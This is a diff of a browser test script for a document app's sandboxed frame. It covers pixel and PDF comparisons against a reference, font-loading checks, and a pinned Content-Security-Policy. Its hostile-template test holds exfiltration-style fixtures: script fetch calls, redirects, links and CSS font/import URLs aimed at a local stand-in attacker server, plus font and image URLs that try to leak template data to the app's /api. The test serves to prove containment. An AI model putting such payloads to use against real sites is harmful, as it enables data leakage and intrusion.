@@ -6,11 +6,14 @@
 // is drawn both ways in Chromium and compared in five captures: the screen at 1280 px and at
 // 390 px (both at 2x) and 768 px (at 1x) and print media, pixel by pixel, and page.pdf(), byte by
 // byte. A sixth runs the app itself (its Vite dev server, on sample data): every sample document
-// that has a page is opened in its Document view at 1440 px, and the paper in the app's sealed
-// frame (src/components/DocumentFrame.tsx) must equal the reference's paper pixel for pixel. The
-// frame's guard is pinned, and a hostile template inside it must run nothing and reach no server.
-// The reference's files are pinned by their sha256 in scripts/reference.sha256. Controls prove the
-// comparison can fail, and checks keep the stylesheet, the view and the captures honest.
+// that has a page is opened in its Document view in windows 1440 and 1024 px wide, and the paper in
+// the app's sealed frame (src/components/DocumentFrame.tsx) must equal the reference's paper pixel
+// for pixel; Print / PDF's frame is printed with page.pdf() and must equal the reference's PDF; and
+// the first document and every print must not wait on, or print without, Inter. The frame's guard
+// is pinned, and a hostile template inside it must run nothing and reach no server but the app's
+// font files. The reference's files are pinned by their sha256 in scripts/reference.sha256, and the
+// documents drawn by theirs in scripts/documents.sha256. Controls prove the comparison can fail,
+// and checks keep the stylesheet, the view and the captures honest.
 //
 // Run with `npm run test:documents` (bundled by scripts/agent-test.mjs). It needs a Chrome or
 // Chromium (CHROME_PATH, else the usual places). When PDFs differ it saves them and, if pdftoppm
@@ -30,7 +33,7 @@ import { PLUGIN_BASES } from '../src/plugins/bases';
 import { documentRefs } from '../src/core/documents/kinds';
 import { madeUpDocuments, sampleDocuments } from '../src/documents/kit/samples';
 import { createServer as viteServer } from 'vite';
-import { DOCUMENT_POLICY, renderDocument } from '../src/documents/render';
+import { DOCUMENT_POLICY, documentPolicy, renderDocument } from '../src/documents/render';
 import { inlineBundle } from '../src/documents/inline';
 import { STANDARD_FONTS } from '../src/documents/server/fonts';
 import { STANDARD as STANDARD_FILES } from '../src/documents/standard';
@@ -116,14 +119,20 @@ console.log(`  Standard with its fonts: ${(STANDARD.css.length / 1024).toFixed(0
 // The frame's whole guard: its sandbox (no scripts, so a template can't use the app's origin) and the
 // page's policy, first in <head>.
 const PINNED_SANDBOX = 'allow-same-origin allow-modals';
-const PINNED_POLICY = "default-src 'none'; style-src 'unsafe-inline'; font-src data:; base-uri 'none'; form-action 'none'";
+// Fonts are the one thing a page may load: on the server, written in as data: (it blocks every
+// request); on screen and in Print / PDF, from the one directory of the app's own origin that holds
+// Inter's files (FONTS in DocumentFrame.tsx), which the app has already loaded.
+const PINNED_POLICY = (fonts) => `default-src 'none'; style-src 'unsafe-inline'; font-src ${fonts}; base-uri 'none'; form-action 'none'`;
 {
   const frame = fs.readFileSync(path.join(ROOT, 'src/components/DocumentFrame.tsx'), 'utf8');
   const sandboxes = [...frame.matchAll(/sandbox(?:=\{|', )(\w+)/g)].map((m) => m[1]);
   check(`DocumentFrame.tsx: the sandbox is "${PINNED_SANDBOX}", both frames use it, and "allow-scripts" appears nowhere`,
     frame.includes(`DOCUMENT_SANDBOX = '${PINNED_SANDBOX}'`) && sandboxes.length === 2 && sandboxes.every((v) => v === 'DOCUMENT_SANDBOX') && !frame.includes('allow-scripts'), `sandbox values: ${sandboxes.join(', ')}`);
   const head = renderDocument(docs[0].model).match(/<head>(<meta[^>]*>)/)?.[1];
-  check('the policy is pinned and is the first thing in every document page\'s <head>', DOCUMENT_POLICY === PINNED_POLICY && head === `<meta http-equiv="Content-Security-Policy" content="${PINNED_POLICY}">`, head);
+  const dir = 'https://app.example/assets/';
+  const screenHead = renderDocument(docs[0].model, STANDARD_FILES, dir).match(/<head>(<meta[^>]*>)/)?.[1];
+  check('the policy is pinned (fonts from data: on the server, from one directory on screen) and is the first thing in every document page\'s <head>',
+    DOCUMENT_POLICY === PINNED_POLICY('data:') && documentPolicy(dir) === PINNED_POLICY(dir) && head === `<meta http-equiv="Content-Security-Policy" content="${PINNED_POLICY('data:')}">` && screenHead === `<meta http-equiv="Content-Security-Policy" content="${PINNED_POLICY(dir)}">`, `${head} ${screenHead}`);
 }
 
 /** Paths in a view that are missing, or not in VIEW_SCHEMA. Null is a present, empty value. */
@@ -411,7 +420,9 @@ async function startApp() {
       s.middlewares.use('/__frame-harness', async (req, res) => {
         const html = `<!doctype html><html lang="en"><head><meta charset="utf-8"><title>Frame harness</title></head><body><div id="root"></div><script type="module">
           import { createElement } from 'react'; import { createRoot } from 'react-dom/client';
-          import { DocumentFrame } from '/src/components/DocumentFrame.tsx';
+          import * as frame from '/src/components/DocumentFrame.tsx';
+          const { DocumentFrame } = frame;
+          window.fonts = frame.FONTS;
           const root = createRoot(document.getElementById('root'));
           let first; // one bundle for the page's life, so a second model patches the frame
           window.show = (model, bundle) => root.render(createElement(DocumentFrame, { model, bundle: (first ??= bundle), title: 'Harness' }));
@@ -444,19 +455,21 @@ function framedPaper(page, label) {
   }, label, { timeout: 15000 }).then((h) => h.jsonValue());
 }
 
-/** A rectangle of the page, at 1x, the window made tall enough to hold it. Whole rows only. */
-async function clip(page, cdp, r) {
-  await page.setViewportSize({ width: 1440, height: Math.ceil(r.y + r.height) + 40 });
+/** A rectangle of the page, at 1x, the window `width` wide and tall enough to hold it. Whole rows only. */
+async function clip(page, cdp, r, width) {
+  await page.setViewportSize({ width, height: Math.ceil(r.y + r.height) + 40 });
   const { data } = await cdp.send('Page.captureScreenshot', { format: 'png', optimizeForSpeed: true, clip: { x: r.x, y: r.y, width: r.width, height: Math.floor(r.height), scale: 1 } });
   return Buffer.from(data, 'base64');
 }
 
 /**
- * Opens every sample document that has a page in the app, in its Document view at 1440 px, and
- * compares the paper with the reference's paper at the same width. Returns the ones that differ.
+ * Opens every sample document that has a page in the app, in its Document view in a window `width`
+ * wide, and compares the paper with the reference's paper in a window as wide. Returns the ones
+ * that differ, and those whose page has anything written in as data: (on screen, the frame uses
+ * the app's own font files).
  */
-async function appCaptures(browser, base) {
-  const context = await browser.newContext({ viewport: { width: 1440, height: 900 } });
+async function appCaptures(browser, base, width) {
+  const context = await browser.newContext({ viewport: { width, height: 900 } });
   const reference = await context.newPage();
   await reference.goto(`${ORIGIN}/reference.html`, { waitUntil: 'load' });
   const refCdp = await context.newCDPSession(reference);
@@ -467,35 +480,178 @@ async function appCaptures(browser, base) {
   await page.goto(`${base}/`);
   await page.locator('nav[aria-label="Main"]').waitFor({ state: 'attached', timeout: 60000 });
   const differing = [];
+  const inlined = [];
   for (const doc of appDocs) {
     const label = `${documentView(doc.model).name} document`;
-    await page.setViewportSize({ width: 1440, height: 900 });
-    await page.evaluate((to) => { history.pushState(null, '', to); dispatchEvent(new PopStateEvent('popstate')); scrollTo(0, 0); }, doc.route);
-    const view = page.getByRole('group', { name: 'View' }).getByRole('button', { name: 'Document', exact: true });
-    if ((await view.getAttribute('aria-pressed')) !== 'true') await view.click();
+    await page.setViewportSize({ width, height: 900 });
+    await openPage(page, doc.route, 'Document');
     const paper = await framedPaper(page, label).catch(() => null);
     if (!paper) { differing.push(`${doc.id} (no document in the frame${errors.length ? `: ${errors.join('; ')}` : ''})`); continue; }
-    const theirs = await step('app 1440', () => clip(page, cdp, paper));
+    if (await page.evaluate(() => /url\(\s*['"]?data:/.test(document.querySelector('main iframe').contentDocument.head.innerHTML))) inlined.push(doc.id);
+    const theirs = await step(`app ${width}`, () => clip(page, cdp, paper, width));
     // The paper's rounded corners show what is behind it: the app's page, so the reference's too.
     const behind = await page.evaluate(() => getComputedStyle(document.querySelector('main .page')).backgroundColor);
     await reference.evaluate((c) => (document.documentElement.style.background = c), behind);
-    await reference.setViewportSize({ width: 1440, height: 900 });
+    await reference.setViewportSize({ width, height: 900 });
     // Today's paper where the app had it, in a column of the app's width: a rotated stamp is drawn
     // a little differently at another place on the page.
     await reference.evaluate(({ column, y }) => Object.assign(document.getElementById('screen').style, { marginLeft: `${column.x}px`, width: `${column.width}px`, marginTop: `${y - 4}px` }), paper);
     await reference.evaluate((m) => window.renderReact(m), { ...doc.model, kind: FROZEN_KINDS[doc.model.kind] ?? doc.model.kind });
     await reference.evaluate(() => document.fonts.ready);
     const r = await reference.evaluate(() => { const b = document.querySelector('#screen .budget-doc').getBoundingClientRect(); return { x: b.x + scrollX, y: b.y + scrollY, width: b.width, height: b.height }; });
-    const ours = await step('reference app 1440', () => clip(reference, refCdp, r));
+    const ours = await step(`reference app ${width}`, () => clip(reference, refCdp, r, width));
     const px = differingPixels(ours, theirs);
     if (px) {
-      fs.writeFileSync(path.join(DIFFS, `${doc.id}.app-1440.reference.png`), ours);
-      fs.writeFileSync(path.join(DIFFS, `${doc.id}.app-1440.app.png`), theirs);
+      fs.writeFileSync(path.join(DIFFS, `${doc.id}.app-${width}.reference.png`), ours);
+      fs.writeFileSync(path.join(DIFFS, `${doc.id}.app-${width}.app.png`), theirs);
       differing.push(`${doc.id} (${px === Infinity ? `paper ${r.width}×${r.height} against ${paper.width}×${paper.height}` : `${px} px`})`);
     }
   }
   await context.close();
-  return differing;
+  return { differing, inlined };
+}
+
+/** Goes to a page by the app's own navigation (no reload) and shows the view named `view`, or the first. */
+async function openPage(page, route, view) {
+  await page.evaluate((to) => { history.pushState(null, '', to); dispatchEvent(new PopStateEvent('popstate')); scrollTo(0, 0); }, route);
+  const views = page.getByRole('group', { name: 'View' }).getByRole('button');
+  const button = view ? views.filter({ hasText: new RegExp(`^${view}$`) }) : views.first();
+  if ((await button.getAttribute('aria-pressed')) !== 'true') await button.click();
+}
+
+/**
+ * Clicks Print / PDF and waits for the print frame to call print(), which it does instead of
+ * printing. Resolves with the frame's page as it is then (its HTML, whether its fonts loaded, the
+ * frames' policy), or with what the page says instead within `ms`.
+ */
+async function printed(page, ms = 15000) {
+  const result = page.evaluate((ms) => new Promise((resolve) => {
+    const get = Object.getOwnPropertyDescriptor(HTMLIFrameElement.prototype, 'contentWindow').get;
+    Object.defineProperty(HTMLIFrameElement.prototype, 'contentWindow', {
+      configurable: true,
+      get() {
+        const w = get.call(this);
+        if (w && this.getAttribute('aria-hidden') === 'true') {
+          const frame = this;
+          w.print = () => {
+            const d = frame.contentDocument;
+            resolve({
+              html: `<!doctype html>${d.documentElement.outerHTML}`,
+              titled: d.title === document.title,
+              fonts: [...d.fonts].filter((f) => f.status !== 'unloaded').map((f) => `${f.family} ${f.unicodeRange.slice(0, 12)} ${f.status}`),
+              inter: d.fonts.check('13px "Inter Variable"') && [...d.fonts].some((f) => f.family.includes('Inter') && f.status === 'loaded'),
+            });
+          };
+        }
+        return w;
+      },
+    });
+    setTimeout(() => resolve({ said: document.querySelector('main [role=alert]')?.textContent ?? null }), ms);
+  }), ms);
+  await page.getByRole('button', { name: 'Print / PDF' }).click();
+  return result;
+}
+
+/**
+ * Print / PDF from the app: for one document of each kind, what the print frame holds when it
+ * calls print() is printed with page.pdf(), as Chrome prints it, and must equal the reference's PDF.
+ * Its title is the browser tab's (the file name browsers suggest), so the PDF is made with the
+ * document's name as the reference's is, once that's checked.
+ * Then the fonts: the first document of a session must not wait on a font file the app hasn't
+ * loaded, and Print / PDF must print in Inter or say it can't, never print in a fallback font.
+ * Returns [what, ok, detail] for each check.
+ */
+async function appPrints(browser, base) {
+  const out = [];
+  const context = await browser.newContext({ viewport: { width: 1440, height: 900 } });
+  const pdfContext = await browser.newContext({ deviceScaleFactor: 1 });
+  const reference = await openTab(pdfContext, MODES.find((m) => m.pdf), '/reference.html');
+  const pdfPage = await pdfContext.newPage();
+  await pdfPage.emulateMedia({ media: 'print' });
+  const page = await context.newPage();
+  await page.goto(`${base}/`);
+  await page.locator('nav[aria-label="Main"]').waitFor({ state: 'attached', timeout: 60000 });
+  const kinds = Object.values(Object.groupBy(appDocs, (d) => d.kind)).map((g) => g[0]);
+  // Every kind, and the longest bill or budget, which prints on more than one page.
+  const longest = appDocs.filter((d) => !kinds.includes(d)).sort((a, b) => JSON.stringify(b.model).length - JSON.stringify(a.model).length)[0];
+  const differing = [], unfonted = [];
+  let pages = 0;
+  for (const doc of [...kinds, longest]) {
+    // From the record's own view, not the Document view: Print / PDF prints from any view.
+    await openPage(page, doc.route, null);
+    await page.getByRole('heading', { level: 1 }).first().waitFor();
+    const got = await printed(page);
+    if (!got.html) { differing.push(`${doc.id} (nothing printed${got.said ? `: ${got.said}` : ''})`); continue; }
+    if (!got.inter || got.fonts.some((f) => !f.endsWith(' loaded'))) unfonted.push(`${doc.id} (${got.fonts.join(', ') || 'no fonts'})`);
+    if (!got.titled) differing.push(`${doc.id} (its title is not the tab's)`);
+    await pdfContext.route(`${base}/__printed`, (r) => r.fulfill({ contentType: 'text/html', body: got.html }));
+    await pdfPage.goto(`${base}/__printed`, { waitUntil: 'load' });
+    await pdfPage.evaluate(async (name) => { document.title = name; await document.fonts.ready; }, doc.model.name);
+    const theirs = await step('app print', () => pdfPage.pdf({ preferCSSPageSize: true, printBackground: true }));
+    await pdfContext.unroute(`${base}/__printed`);
+    const { bytes: ours } = await captureReference(reference, doc.model);
+    pages = Math.max(pages, pdfPages(ours));
+    if (!samePdf(ours, theirs)) {
+      fs.writeFileSync(path.join(DIFFS, `${doc.id}.app-print.reference.pdf`), ours);
+      fs.writeFileSync(path.join(DIFFS, `${doc.id}.app-print.app.pdf`), theirs);
+      differing.push(`${doc.id} (${pdfPages(ours)} pages against ${pdfPages(theirs)})`);
+    }
+  }
+  const tried = kinds.length + 1;
+  out.push([`Print / PDF from the app: ${tried - differing.length} of ${tried} documents (one of each kind, and one of ${pages} pages) print byte-identical to the reference's PDF, the dates Chrome stamps aside, titled as the tab is`, !differing.length && pages > 1, differing.join(', ') || `the longest printed ${pages} page(s)`]);
+  out.push(['Print / PDF from the app: each printed in Inter, every font it asked for loaded before print()', !unfonted.length, unfonted.join('; ')]);
+  await context.close();
+
+  // The first document of a session, with every font file the app hasn't already loaded held back 10 s.
+  {
+    const ctx = await browser.newContext({ viewport: { width: 1440, height: 900 } });
+    const p = await ctx.newPage();
+    const loaded = new Set();
+    p.on('requestfinished', (r) => r.url().endsWith('.woff2') && loaded.add(r.url()));
+    await p.goto(`${base}/`);
+    await p.locator('nav[aria-label="Main"]').waitFor({ state: 'attached', timeout: 60000 });
+    await p.waitForFunction(() => [...document.fonts].some((f) => f.family.includes('Inter') && f.status === 'loaded'));
+    p.removeAllListeners('requestfinished');
+    const held = [];
+    // A font file, however it is asked for (not the dev server's `?import&url` modules naming one).
+    await ctx.route(/\.woff2$/, async (r) => {
+      if (loaded.has(r.request().url())) return r.continue();
+      held.push(r.request().url().split('/').pop());
+      await new Promise((x) => setTimeout(x, 10000));
+      await r.continue().catch(() => {});
+    });
+    const doc = appDocs[0];
+    const t0 = performance.now();
+    await openPage(p, doc.route, 'Document');
+    const paper = await framedPaper(p, `${documentView(doc.model).name} document`).catch(() => null);
+    const ms = performance.now() - t0;
+    out.push([`the first document of a session shows in Inter in ${(ms / 1000).toFixed(1)} s with every font file but those the app has loaded (${[...loaded].map((u) => u.split('/').pop()).join(', ')}) held back 10 s`, !!paper && ms < 5000, `${paper ? '' : 'no document in 15 s; '}held ${held.join(', ') || 'none'}`]);
+    // Its policy: fonts from one directory of the app's origin, which every font it names is in.
+    const framed = await p.evaluate(() => {
+      const d = document.querySelector('main iframe').contentDocument;
+      return { policy: d.querySelector('meta[http-equiv="Content-Security-Policy"]')?.content, urls: [...d.head.innerHTML.matchAll(/url\(([^)]*)\)/g)].map((m) => m[1]) };
+    });
+    const dir = framed.policy?.match(/font-src (\S+);/)?.[1] ?? '';
+    out.push([`the frame's policy is the pinned one, its fonts from one directory of the app's origin (${dir.replace(base, '')}), where every font its page names is`,
+      framed.policy === PINNED_POLICY(dir) && dir.startsWith(`${base}/`) && dir.endsWith('/') && dir.length > base.length + 1 && framed.urls.length > 0 && framed.urls.every((u) => u.startsWith(dir)), `${framed.policy}; ${framed.urls.slice(0, 3).join(', ')}`]);
+    await ctx.close();
+  }
+
+  // Print / PDF with Inter's files failing: it must say so, and not print.
+  {
+    const ctx = await browser.newContext({ viewport: { width: 1440, height: 900 } });
+    await ctx.route(/\.woff2$/, (r) => r.abort());
+    const p = await ctx.newPage();
+    await p.goto(`${base}/`);
+    await p.locator('nav[aria-label="Main"]').waitFor({ state: 'attached', timeout: 60000 });
+    await openPage(p, appDocs[0].route, 'Document');
+    await p.getByRole('heading', { level: 1 }).first().waitFor();
+    const got = await printed(p, 8000);
+    out.push(['Print / PDF with Inter\'s files failing does not print in another font: it says why instead', !got.html && /font/i.test(got.said ?? ''), got.html ? `printed with fonts ${got.fonts.join(', ') || 'none'}` : `said ${JSON.stringify(got.said)}`]);
+    await ctx.close();
+  }
+  await pdfContext.close();
+  return out;
 }
 
 /**
@@ -510,6 +666,17 @@ async function hostile(browser, base) {
   await new Promise((r) => evil.listen(0, '127.0.0.1', r));
   const EVIL = `http://127.0.0.1:${evil.address().port}`;
   const pwn = (what) => `try{(window.top.__pwned=window.top.__pwned||[]).push('${what}')}catch(e){(window.__pwned=window.__pwned||[]).push('${what}')}`;
+  const context = await browser.newContext({ viewport: { width: 1280, height: 900 } });
+  const page = await context.newPage();
+  const popups = [];
+  context.on('page', (p) => popups.push(p.url()));
+  // Every request the frame makes that reaches the app's own origin (the policy refuses the rest
+  // before they leave the browser): fonts, from the one directory it names.
+  const ours = [];
+  context.on('requestfinished', (r) => r.frame() !== page.mainFrame() && r.url().startsWith(base) && ours.push(r.url()));
+  await page.goto(`${base}/__frame-harness`);
+  await page.waitForFunction(() => window.show);
+  const FONTS = (await page.evaluate(() => window.fonts)) ?? `${base}/(no FONTS from DocumentFrame)/`;
   const bundle = {
     document: `<div id="hostile"><h1>{{name}}</h1>
 <script>${pwn('script')};fetch('${EVIL}/fetch')</script>
@@ -519,18 +686,15 @@ async function hostile(browser, base) {
 <meta http-equiv="refresh" content="1;url=${EVIL}/refresh">
 <a id="hostile-plain" href="${EVIL}/plain">Plain link</a> <a id="hostile-top" href="${EVIL}/top" target="_top">Top link</a> <a id="hostile-blank" href="${EVIL}/blank" target="_blank">Blank link</a>
 <iframe src="${EVIL}/frame" title="inner"></iframe><object data="${EVIL}/object"></object><video src="${EVIL}/video.mp4" autoplay></video>
+<style>@font-face{font-family:Leak;src:url(${FONTS}leak-{{meta.0.text}}.woff2)} @font-face{font-family:Api;src:url(${base}/api/leak-{{meta.0.text}}.woff2)}</style>
+<p style="font-family:Leak">leak</p><p style="font-family:Api">api</p><img alt="api" src="${base}/api/img-{{meta.0.text}}.png">
 <div class="hostile-bg">bg</div><div class="hostile-overlay">OVERLAY</div></div>`,
     partials: {},
     css: `@import url(${EVIL}/import.css); @font-face{font-family:Evil;src:url(${EVIL}/font.woff2)} #hostile{font-family:Evil}
+@font-face{font-family:ApiCss;src:url(${base}/api/font.woff2)} h1{font-family:ApiCss}
 .hostile-bg{background:url(${EVIL}/bg.png)} html, body, :root { background: red !important; --primary: red !important; }
 .hostile-overlay { position: fixed; inset: 0; background: rgb(255 0 0 / 0.35); z-index: 2147483647; }`,
   };
-  const context = await browser.newContext({ viewport: { width: 1280, height: 900 } });
-  const page = await context.newPage();
-  const popups = [];
-  context.on('page', (p) => popups.push(p.url()));
-  await page.goto(`${base}/__frame-harness`);
-  await page.waitForFunction(() => window.show);
   const model = docs[0].model;
   const shown = (name) => page.waitForFunction((name) => {
     const f = document.querySelector('iframe');
@@ -562,6 +726,8 @@ async function hostile(browser, base) {
     [`its sandbox is "${PINNED_SANDBOX}"`, state.sandbox === PINNED_SANDBOX, state.sandbox ?? state.error],
     ['no script or handler ran, in the frame or the page', Array.isArray(state.pwned) && !state.pwned.length, (state.pwned ?? []).join(', ') || state.error],
     ['its server got 0 requests, through a patch, links, a form and a refresh', !requests.length, requests.join(', ')],
+    [`on the app's own origin it reached only the fonts' directory (${FONTS.replace(base, '')}), as fonts no script can read: ${ours.length} request(s), ${ours.map((u) => u.replace(FONTS, '')).join(', ') || 'none'}; none to /api`,
+      ours.every((u) => u.startsWith(FONTS)) && !ours.some((u) => u.includes('/api/')), ours.join(', ')],
     ['each link and the form were clicked, and the page and the frame stayed where they were, and nothing opened', !unclicked.length && state.top === '/__frame-harness' && state.frameUrl === 'about:srcdoc' && !popups.length, `${unclicked.length ? `could not click ${unclicked.join(', ')}; ` : ''}${state.top} ${state.frameUrl} ${popups.join(', ')}`],
     ['its styles stayed inside the frame', state.background === 'rgba(0, 0, 0, 0)', state.background],
   ];
@@ -642,17 +808,20 @@ function saved(diff, tab, ref, name, tmp) {
   return tab.mode.pdf ? pdfPixels(ref, diff.bytes, tmp) : `${diff.px} px`;
 }
 
-// The app's captures and the hostile template run beside the others, in a browser of their own.
+// The app's captures, its printing and the hostile template run beside the others, in two browsers
+// of their own: one captures at 1440 px and then tries the hostile template, the other at 1024 px
+// and then prints.
 const appRun = (async () => {
-  const [vite, browser] = await Promise.all([startApp(), chromium.launch({ executablePath: chrome() })]);
+  const [vite, wide, narrow] = await Promise.all([startApp(), chromium.launch({ executablePath: chrome() }), chromium.launch({ executablePath: chrome() })]);
   const base = vite.resolvedUrls.local[0].replace(/\/$/, '');
-  const t0 = performance.now();
-  const differing = await appCaptures(browser, base);
-  const t1 = performance.now();
-  const checks = await hostile(browser, base);
-  await browser.close();
+  const timed = async (fn) => { const t0 = performance.now(); const r = await fn(); return [r, (performance.now() - t0) / 1000]; };
+  const [[[at1440, s1440], [checks, sHostile]], [[at1024, s1024], [prints, sPrints]]] = await Promise.all([
+    (async () => [await timed(() => appCaptures(wide, base, 1440)), await timed(() => hostile(wide, base))])(),
+    (async () => [await timed(() => appCaptures(narrow, base, 1024)), await timed(() => appPrints(narrow, base))])(),
+  ]);
+  await Promise.all([wide.close(), narrow.close()]);
   await vite.close();
-  return { differing, checks, seconds: [(t1 - t0) / 1000, (performance.now() - t1) / 1000] };
+  return { captures: { 1440: at1440, 1024: at1024 }, prints, contained: checks, seconds: `captures at 1440 px ${s1440.toFixed(1)} s then the hostile template ${sHostile.toFixed(1)} s; at 1024 px ${s1024.toFixed(1)} s then printing ${sPrints.toFixed(1)} s` };
 })();
 
 let next = 0;
@@ -682,9 +851,9 @@ await Promise.all(Array.from({ length: WORKERS }, async (_, w) => {
 }));
 phase('captures');
 await Promise.all(browsers.map((b) => b.close()));
-const { differing: appDiffering, checks: contained, seconds } = await appRun;
+const { captures: app, prints, contained, seconds } = await appRun;
 phase('app (beside the captures)');
-console.log(`  the app's captures took ${seconds[0].toFixed(1)} s and the hostile template ${seconds[1].toFixed(1)} s, beside the others`);
+console.log(`  the app: ${seconds}, beside the others`);
 server.close();
 fs.rmSync(tmpRoot, { recursive: true, force: true });
 
@@ -704,7 +873,11 @@ check(`control, "subtotal" → "subtotaI" in the template: exactly the ${expecte
 const keepBudgets = keepFailed.filter((id) => ['proposal', 'change-order'].includes(docs.find((d) => d.id === id).kind)).length;
 check(`control, keep inverted in the template: the PDFs of ${keepBudgets} proposals and change orders and ${keepFailed.length - keepBudgets} other documents differ`, keepBudgets > 0);
 check(`control, --bd-muted one unit off in style.css: all ${colourDocs.size} documents tried, one of each kind, differ at 768 px (${colourFailed.length} differ)`, colourFailed.length === colourDocs.size);
-check(`app 1440: ${appDocs.length - appDiffering.length} of ${appDocs.length} sample documents with a page at 0 differing pixels inside the paper, in the app's frame`, appDocs.length > 0 && !appDiffering.length, appDiffering.slice(0, 8).join(', '));
+for (const [width, { differing, inlined }] of Object.entries(app).reverse()) {
+  check(`app ${width}: ${appDocs.length - differing.length} of ${appDocs.length} sample documents with a page at 0 differing pixels inside the paper, in the app's frame`, appDocs.length > 0 && !differing.length, differing.slice(0, 8).join(', '));
+  check(`app ${width}: nothing is written in as data: on screen, in any of the ${appDocs.length} documents' frames`, !inlined.length, inlined.slice(0, 8).join(', '));
+}
+for (const [what, ok, detail] of prints) check(what, ok, detail);
 for (const [what, ok, detail] of contained) check(`hostile template in the frame: ${what}`, ok, detail);
 phase('results');
 console.log(`  phases: ${phases.join(', ')}`);
